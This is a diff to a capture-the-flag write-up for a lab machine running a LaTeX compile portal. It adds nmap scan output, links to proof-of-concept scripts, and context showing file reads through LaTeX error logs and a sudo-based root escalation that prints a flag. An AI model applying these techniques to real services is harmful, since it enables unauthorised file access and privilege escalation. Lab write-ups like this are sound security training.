@@ -11,12 +11,17 @@ Ashenroot runs DocForge, a LaTeX compilation portal, on the portal.ashenroot.ulf
 ## Recon
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.112.28
+# Nmap 7.98 scan initiated Sun Dec 13 15:17:23 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.112.28
+Nmap scan report for portal.ashenroot.ulfr (10.10.112.28)
+Host is up (0.21s latency).
+Not shown: 65531 filtered tcp ports (no-response)
 PORT     STATE SERVICE
 22/tcp   open  ssh
 80/tcp   open  http
 3306/tcp open  mysql
 8080/tcp open  http-proxy
+
+# Nmap done at Sun Dec 13 15:18:29 2026 -- 1 IP address (1 host up) scanned in 65.88 seconds
 ```
 
 Nmap resolved the box as portal.ashenroot.ulfr, which is the vhost the web app answers on. The other ports are SSH, MySQL, and an HTTP proxy port that played no part in the chain. We mapped the vhost in /etc/hosts.
@@ -89,6 +94,10 @@ seg = log[i+8:i+2000].split("\n!")[0].split("\nl.")[0].strip()
 print(seg.replace("\n", " ").strip()[:250])
 ```
 
+<strong>Download:</strong> [probe.tex](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/ashenroot/probe.tex)
+
+<strong>Download:</strong> [rl.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/ashenroot/rl.py)
+
 A second variant, readfile.py, shows N lines from one compile, which is faster for paging through source files:
 
 ```bash
@@ -112,6 +121,8 @@ for m in re.findall(r"l.\d+ ([^\n!]+)", t):
     if s and s not in lines: lines.append(s)
 print("\n".join(lines[:N]))
 ```
+
+<strong>Download:</strong> [readfile.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/ashenroot/readfile.py)
 
 The nginx vhost file is readable, and it points the webroot at /var/www/portal. The database config was the next target.
 
@@ -219,6 +230,8 @@ $ sudo -n /usr/bin/python3 /opt/review/processor.py 4
 $ cat /tmp/rf
 nestcon{root_a3032904a0238891}
 ```
+
+<strong>Download:</strong> [build_pyc.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/ashenroot/build_pyc.py)
 
 These commands ran as review_svc inside the shell from the D-Bus injection, with stdout captured to /tmp and read back. The PDF error is expected and harmless: load_config runs before the processor looks for the document. If the sudo trigger slips, a root cron re-runs the processor every five minutes, but the direct trigger is immediate.
 
